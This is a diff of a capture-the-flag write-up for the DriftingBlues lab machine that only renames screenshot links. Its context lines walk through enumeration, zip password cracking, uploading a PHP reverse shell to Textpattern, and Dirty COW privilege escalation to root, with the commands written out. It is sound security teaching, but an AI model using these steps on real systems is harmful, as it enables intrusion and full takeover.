@@ -21,7 +21,7 @@ I downloaded the machine and imported it into the virtualizer. Same note as the 
 
 For networking I reused the isolated `ctf-lab` virtual network and put both Kali and the target on it. This time the `rtl8139` model did not bring the interface up, so I switched the target to the `e1000e` NIC model, which the Debian kernel was happy with, and the box came up on the network.
 
-![The target's virtual NIC set to e1000e on the isolated ctf-lab network](<images/Pasted image 20261222111820.png>)
+![The target's virtual NIC set to e1000e on the isolated ctf-lab network](images/01-nic-e1000e-ctf-lab.png)
 
 ## 1. Reconnaissance
 
@@ -33,7 +33,7 @@ nmap -sn 192.168.56.0/24
 
 The `-sn` flag is a ping sweep with no port scan. Three hosts answered: the gateway (`.1`), my Kali box (`.10`), and the target at **192.168.56.170**.
 
-![Ping sweep showing three live hosts, the target at .170](<images/Pasted image 20261222113728.png>)
+![Ping sweep showing three live hosts, the target at .170](images/02-nmap-ping-sweep.png)
 
 A quick ping confirmed it was alive and responding.
 
@@ -41,7 +41,7 @@ A quick ping confirmed it was alive and responding.
 ping -c 3 192.168.56.170
 ```
 
-![The target replies to ping](<images/Pasted image 20261222113941.png>)
+![The target replies to ping](images/03-ping-target.png)
 
 With the address confirmed, I ran a fast TCP scan of the common ports and saved the output.
 
@@ -51,7 +51,7 @@ nmap -F 192.168.56.170 -oN tcp-scan.txt
 
 Only one port came back: **80/tcp (http)**. A very narrow surface.
 
-![Fast TCP scan: only port 80 open](<images/Pasted image 20261222120136.png>)
+![Fast TCP scan: only port 80 open](images/04-nmap-fast-tcp.png)
 
 UDP is easy to ignore and sometimes the way in, so I scanned it too. Everything came back in ignored states, nothing useful.
 
@@ -59,7 +59,7 @@ UDP is easy to ignore and sometimes the way in, so I scanned it too. Everything 
 nmap -F -sU 192.168.56.170 -oN upd-scan.txt
 ```
 
-![UDP scan: all ports in ignored states](<images/Pasted image 20261222120438.png>)
+![UDP scan: all ports in ignored states](images/05-nmap-udp.png)
 
 Because the TCP surface was so small, I did not want to miss a service on a high port, so I ran a full scan across all 65,535 ports.
 
@@ -69,7 +69,7 @@ sudo nmap -sS -p- -n -Pn -T4 192.168.56.170 -oN fullportscan.txt
 
 It confirmed the picture: port **80** really is the only thing open. Whatever the way in was, it lived in the web application.
 
-![Full TCP scan across all ports, still only 80 open](<images/Pasted image 20261222124545.png>)
+![Full TCP scan across all ports, still only 80 open](images/06-nmap-full-tcp.png)
 
 ## 2. Enumeration
 
@@ -81,23 +81,23 @@ nmap -p 80 -A -T3 192.168.56.170 -oN escan1.txt
 
 This gave me the first real details: **Apache httpd 2.2.22 ((Debian))**, a page titled `driftingblues`, an OS fingerprint of **Linux 3.2 to 3.16**, and, importantly, `robots.txt` with one disallowed entry pointing at **`/textpattern/textpattern`**. That last line named both a CMS and its admin path.
 
-![Full service and OS detection: Apache 2.2.22, robots.txt pointing at /textpattern/textpattern](<images/Pasted image 20261222125714.png>)
+![Full service and OS detection: Apache 2.2.22, robots.txt pointing at /textpattern/textpattern](images/07-nmap-service-os.png)
 
 As an alternative I also confirmed the open port from Metasploit's TCP port scanner, which agreed: 80 open.
 
-![The Metasploit auxiliary port scanner confirms 80 open](<images/Pasted image 20261222131137.png>)
+![The Metasploit auxiliary port scanner confirms 80 open](images/08-msf-portscan.png)
 
 Then I opened the site in a browser. The page is a plain "Drifting Blues Tech" notice, "please don't hack / enough is enough!!!", over an album cover image.
 
-![The DriftingBlues web page: please don't hack, enough is enough](<images/Pasted image 20261222131922.png>)
+![The DriftingBlues web page: please don't hack, enough is enough](images/09-web-page.png)
 
 I read the page source, which is always worth doing. There was an HTML comment telling me to "please hack vvmlist.github.io instead." That is a distraction aimed off the box, so I noted it and moved on.
 
-![An HTML comment in the page source pointing at an external site](<images/Pasted image 20261222132149.png>)
+![An HTML comment in the page source pointing at an external site](images/10-page-source-comment.png)
 
 The browser network tab showed the only extra resource the page pulled was `db.png`, the album image. Nothing hidden in there.
 
-![The network tab shows the page only loads db.png](<images/Pasted image 20261222132452.png>)
+![The network tab shows the page only loads db.png](images/11-network-tab-dbpng.png)
 
 Next I ran nikto for a broader look at the web server.
 
@@ -107,9 +107,9 @@ nikto -h http://192.168.56.170 -o niktoscan.txt
 
 It flagged the server as **Apache 2.2.22 (Debian)**, an ETag inode leak (`CVE-2003-1418`), the allowed methods **OPTIONS, GET, HEAD, POST**, and the default `/icons/README` file. Useful context, but nothing directly exploitable.
 
-![nikto results, part one: Apache 2.2.22, ETag inode leak](<images/Pasted image 20261222133924.png>)
+![nikto results, part one: Apache 2.2.22, ETag inode leak](images/12-nikto-part1.png)
 
-![nikto results, part two: allowed methods and /icons/README](<images/Pasted image 20261222134036.png>)
+![nikto results, part two: allowed methods and /icons/README](images/13-nikto-part2.png)
 
 The real work was directory brute forcing. I ran gobuster with a common wordlist and a few extensions.
 
@@ -117,31 +117,31 @@ The real work was directory brute forcing. I ran gobuster with a common wordlist
 gobuster dir -u http://192.168.56.170 -w /usr/share/wordlists/dirb/common.txt -x php,txt,html
 ```
 
-![gobuster starting against the web root](<images/Pasted image 20261222140537.png>)
+![gobuster starting against the web root](images/14-gobuster-start.png)
 
 It found `db`, `index.html`, `robots.txt`, a `server-status` (403), and a **301 redirect to `/textpattern/`**, which lined up with the robots hint.
 
-![gobuster results: textpattern, robots, db and more](<images/Pasted image 20261222140604.png>)
+![gobuster results: textpattern, robots, db and more](images/15-gobuster-results.png)
 
 So I read `robots.txt` directly. It disallowed `/textpattern/textpattern`, and below that left a very on the nose hint: **"dont forget to add .zip extension to your dir-brute ;)"**.
 
-![robots.txt disallowing the CMS path and hinting at a .zip dir-brute](<images/Pasted image 20261222141203.png>)
+![robots.txt disallowing the CMS path and hinting at a .zip dir-brute](images/16-robots-txt.png)
 
 Browsing to `/textpattern/textpattern/` confirmed the lead: a **Textpattern** CMS login panel, with "driftingblues" in the footer.
 
-![The Textpattern admin login panel](<images/Pasted image 20261222141637.png>)
+![The Textpattern admin login panel](images/17-textpattern-login.png)
 
 Textpattern is a free, open source PHP CMS, so it was worth looking up what public exploits existed for it.
 
-![Textpattern described as an open source PHP CMS](<images/Pasted image 20261222151823.png>)
+![Textpattern described as an open source PHP CMS](images/18-textpattern-cms.png)
 
 ## 3. Cracking the password protected zip
 
 Before chasing a login I checked what the exploits actually required. The notable Textpattern exploits, the **4.8.8** and **4.8.3** arbitrary file upload / RCE entries, are both **authenticated**. That meant I needed valid credentials first, which turned my attention back to the `.zip` hint in `robots.txt`.
 
-![Exploit-DB: Textpattern 4.8.8 authenticated file upload / RCE](<images/Pasted image 20261222152343.png>)
+![Exploit-DB: Textpattern 4.8.8 authenticated file upload / RCE](images/19-edb-textpattern-488.png)
 
-![Exploit-DB: Textpattern 4.8.3 authenticated RCE (CVE-2021-47888)](<images/Pasted image 20261222152646.png>)
+![Exploit-DB: Textpattern 4.8.3 authenticated RCE (CVE-2021-47888)](images/20-edb-textpattern-483.png)
 
 I re-ran gobuster, this time adding the `zip` extension as the hint suggested. A short wordlist only returned the `.hta*` noise, so I switched to a larger list.
 
@@ -149,7 +149,7 @@ I re-ran gobuster, this time adding the `zip` extension as the hint suggested. A
 gobuster dir -u http://192.168.56.170/ -w /usr/share/wordlists/dirb/common.txt -x zip
 ```
 
-![gobuster with the zip extension, first pass](<images/Pasted image 20261222164243.png>)
+![gobuster with the zip extension, first pass](images/21-gobuster-zip-first.png)
 
 ```bash
 gobuster dir -u http://192.168.56.170/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x zip
@@ -157,7 +157,7 @@ gobuster dir -u http://192.168.56.170/ -w /usr/share/wordlists/dirbuster/directo
 
 The bigger list paid off: a **`spammer`** entry and a **`spammer.zip`**, both returning 200.
 
-![gobuster with the medium wordlist finds spammer and spammer.zip](<images/Pasted image 20261222164810.png>)
+![gobuster with the medium wordlist finds spammer and spammer.zip](images/22-gobuster-zip-medium.png)
 
 I pulled both down with wget.
 
@@ -166,9 +166,9 @@ wget http://192.168.56.170/spammer
 wget http://192.168.56.170/spammer.zip
 ```
 
-![Downloading spammer](<images/Pasted image 20261222164954.png>)
+![Downloading spammer](images/23-wget-spammer.png)
 
-![Downloading spammer.zip](<images/Pasted image 20261222165109.png>)
+![Downloading spammer.zip](images/24-wget-spammer-zip.png)
 
 Trying to unzip it immediately asked for a password, so the archive was encrypted.
 
@@ -176,7 +176,7 @@ Trying to unzip it immediately asked for a password, so the archive was encrypte
 unzip spammer.zip
 ```
 
-![unzip prompts for a password on creds.txt](<images/Pasted image 20261222165337.png>)
+![unzip prompts for a password on creds.txt](images/25-unzip-encrypted.png)
 
 That is exactly what `zip2john` is for. I extracted the hash from the archive into a file.
 
@@ -185,7 +185,7 @@ zip2john spammer.zip > hashzip.txt
 cat hashzip.txt
 ```
 
-![zip2john producing the PKZIP hash](<images/Pasted image 20261222170403.png>)
+![zip2john producing the PKZIP hash](images/26-zip2john.png)
 
 Then John the Ripper against it. It cracked the zip password quickly: **`myspace4`**.
 
@@ -193,7 +193,7 @@ Then John the Ripper against it. It cracked the zip password quickly: **`myspace
 john hashzip.txt
 ```
 
-![John cracks the zip password: myspace4](<images/Pasted image 20261222170522.png>)
+![John cracks the zip password: myspace4](images/27-john-crack-myspace4.png)
 
 With the password I could open the archive. Inside was `creds.txt`, holding a username and password pair: **`mayer:lionheart`**.
 
@@ -202,35 +202,35 @@ unzip spammer.zip
 cat creds.txt
 ```
 
-![The archive extracts creds.txt, which contains mayer:lionheart](<images/Pasted image 20261222171348.png>)
+![The archive extracts creds.txt, which contains mayer:lionheart](images/28-creds-txt.png)
 
 ## 4. Foothold
 
 I took `mayer:lionheart` back to the Textpattern login panel.
 
-![Logging into Textpattern as mayer](<images/Pasted image 20261222192313.png>)
+![Logging into Textpattern as mayer](images/29-textpattern-login-mayer.png)
 
 The credentials worked and dropped me into the CMS admin area.
 
-![The Textpattern admin dashboard after logging in](<images/Pasted image 20261222192428.png>)
+![The Textpattern admin dashboard after logging in](images/30-textpattern-dashboard.png)
 
 The footer gave the exact version, **Textpattern CMS 4.8.3**, which matches the authenticated RCE I had found earlier. Rather than run the exploit script, I used the simplest route the CMS already offered: an authenticated user can upload files, so I would upload a PHP reverse shell and trigger it.
 
-![The footer confirms Textpattern CMS v4.8.3](<images/Pasted image 20261222192501.png>)
+![The footer confirms Textpattern CMS v4.8.3](images/31-textpattern-version-483.png)
 
 I grabbed pentestmonkey's `php-reverse-shell.php`, the standard one.
 
-![pentestmonkey's php-reverse-shell on GitHub](<images/Pasted image 20261222201436.png>)
+![pentestmonkey's php-reverse-shell on GitHub](images/32-pentestmonkey-github.png)
 
 ```bash
 wget https://raw.githubusercontent.com/pentestmonkey/php-reverse-shell/master/php-reverse-shell.php
 ```
 
-![Downloading php-reverse-shell.php](<images/Pasted image 20261222201709.png>)
+![Downloading php-reverse-shell.php](images/33-wget-php-reverse-shell.png)
 
 I opened it and edited the two lines the script flags with `// CHANGE THIS`: the callback IP and port.
 
-![Editing the IP and port in php-reverse-shell.php](<images/Pasted image 20261222202303.png>)
+![Editing the IP and port in php-reverse-shell.php](images/34-edit-shell-ip-port.png)
 
 I started a netcat listener.
 
@@ -238,13 +238,13 @@ I started a netcat listener.
 nc -nvlp 9300
 ```
 
-![A netcat listener waiting on 9300](<images/Pasted image 20261222201924.png>)
+![A netcat listener waiting on 9300](images/35-nc-listener-9300.png)
 
 Then I uploaded the shell through the CMS file manager. It landed as a Live file.
 
-![php-reverse-shell.php uploaded in the Textpattern file manager](<images/Pasted image 20261222202605.png>)
+![php-reverse-shell.php uploaded in the Textpattern file manager](images/36-textpattern-file-upload.png)
 
-![The uploaded file's edit page in Textpattern](<images/Pasted image 20261222203116.png>)
+![The uploaded file's edit page in Textpattern](images/37-textpattern-file-edit.png)
 
 My first attempt caught nothing, which was my own doing on two counts: I had left the callback IP pointing at the target instead of my Kali box, and uploading the file is not the same as running it. A PHP file only executes when the web server is actually asked for it, so I needed to find where the upload lived. I ran gobuster against the CMS directory.
 
@@ -254,11 +254,11 @@ gobuster dir -u http://192.168.56.170/textpattern/ -w /usr/share/wordlists/dirbu
 
 It listed `images/`, **`files/`** and `themes/`. The file manager stores uploads under `files/`.
 
-![gobuster on /textpattern/ reveals the files/ directory](<images/Pasted image 20261222204123.png>)
+![gobuster on /textpattern/ reveals the files/ directory](images/38-gobuster-files-dir.png)
 
 Browsing to `/textpattern/files/` showed my shell sitting there.
 
-![Index of /textpattern/files/ listing php-reverse-shell.php](<images/Pasted image 20261222204346.png>)
+![Index of /textpattern/files/ listing php-reverse-shell.php](images/39-index-files-dir.png)
 
 I fixed the callback details (my Kali IP, and this time a listener on 9292), re-requested the file from the browser, and the shell called back. The connection landed as **uid=33(www-data)** on `driftingblues`, kernel **3.2.0-4-amd64 Debian**.
 
@@ -266,7 +266,7 @@ I fixed the callback details (my Kali IP, and this time a listener on 9292), re-
 nc -nvlp 9292
 ```
 
-![The reverse shell connects back as www-data on a 3.2 Debian kernel](<images/Pasted image 20261222205303.png>)
+![The reverse shell connects back as www-data on a 3.2 Debian kernel](images/40-reverse-shell-www-data.png)
 
 ## 5. Privilege escalation
 
@@ -277,7 +277,7 @@ whoami
 cat /etc/passwd
 ```
 
-![www-data reads /etc/passwd, only root has a login shell](<images/Pasted image 20261222230033.png>)
+![www-data reads /etc/passwd, only root has a login shell](images/41-passwd-www-data.png)
 
 `sudo` was not even installed, which ruled out the usual sudo misconfiguration path. The useful detail was the kernel: `uname -a` reported **3.2.0-4-amd64 (Debian 3.2.78-1)**, which is old enough to be a kernel exploit candidate.
 
@@ -286,11 +286,11 @@ sudo -l
 uname -a
 ```
 
-![sudo is not found; uname shows a 3.2 kernel](<images/Pasted image 20261222231515.png>)
+![sudo is not found; uname shows a 3.2 kernel](images/42-sudo-uname.png)
 
 A 3.2 kernel points straight at **Dirty COW** (`CVE-2016-5195`). I used the `/etc/passwd` variant (EDB-ID 40839), which writes a new root level user called `firefart` directly into `/etc/passwd`.
 
-![Exploit-DB: Dirty COW, the /etc/passwd method (EDB 40839, CVE-2016-5195)](<images/Pasted image 20261222232442.png>)
+![Exploit-DB: Dirty COW, the /etc/passwd method (EDB 40839, CVE-2016-5195)](images/43-edb-dirtycow.png)
 
 I downloaded the exploit on Kali and renamed it.
 
@@ -299,11 +299,11 @@ wget https://www.exploit-db.com/download/40839
 mv 40839 exploit.c
 ```
 
-![Downloading the Dirty COW exploit and renaming it to exploit.c](<images/Pasted image 20261223010316.png>)
+![Downloading the Dirty COW exploit and renaming it to exploit.c](images/44-download-exploit.png)
 
 To get it onto the target I served it from Kali with a quick HTTP server (`python3 -m http.server 80`) and pulled it down from the shell. A look at `/` showed `/tmp` was world writable, so that was the place to work from.
 
-![Listing / from the www-data shell, /tmp is world writable](<images/Pasted image 20261223010730.png>)
+![Listing / from the www-data shell, /tmp is world writable](images/45-ls-root-dir.png)
 
 On the target I fetched the source, compiled it, and ran it. The exploit asks for a new password for the `firefart` account, and I gave it `1234`.
 
@@ -313,15 +313,15 @@ gcc -pthread exploit.c -o exploit -lcrypt
 ./exploit
 ```
 
-![On the target: wget, gcc compile, and running the exploit](<images/Pasted image 20261223015954.png>)
+![On the target: wget, gcc compile, and running the exploit](images/46-compile-run-exploit.png)
 
 Reading `/etc/passwd` confirmed it worked: a new first line, `firefart:...:0:0:pwned:/root:/bin/bash`, a **uid 0** account sharing root's home.
 
-![/etc/passwd now starts with the firefart root account](<images/Pasted image 20261223021616.png>)
+![/etc/passwd now starts with the firefart root account](images/47-firefart-in-passwd.png)
 
 Switching to it with `su` failed at first with "must be run from a terminal", the usual problem with a raw reverse shell that has no proper tty.
 
-![su firefart fails: must be run from a terminal](<images/Pasted image 20261223033041.png>)
+![su firefart fails: must be run from a terminal](images/48-su-firefart-fails.png)
 
 I spawned a pseudo terminal with Python, then `su firefart` with the password I had set. `id` came back **uid=0(firefart) gid=0(root)**.
 
@@ -330,7 +330,7 @@ python -c 'import pty; pty.spawn("/bin/sh")'
 su firefart
 ```
 
-![A pty is spawned, su firefart succeeds, id shows uid=0](<images/Pasted image 20261223033513.png>)
+![A pty is spawned, su firefart succeeds, id shows uid=0](images/49-pty-su-firefart-root.png)
 
 From there it was root. I went to `/root` and read the flag, which is an ASCII troll face and a "congratulations!" line. Box done.
 
@@ -339,7 +339,7 @@ cd /root
 cat flag.txt
 ```
 
-![The root flag: an ASCII troll face and congratulations](<images/Pasted image 20261223033733.png>)
+![The root flag: an ASCII troll face and congratulations](images/50-root-flag.png)
 
 ## 6. Lessons
 
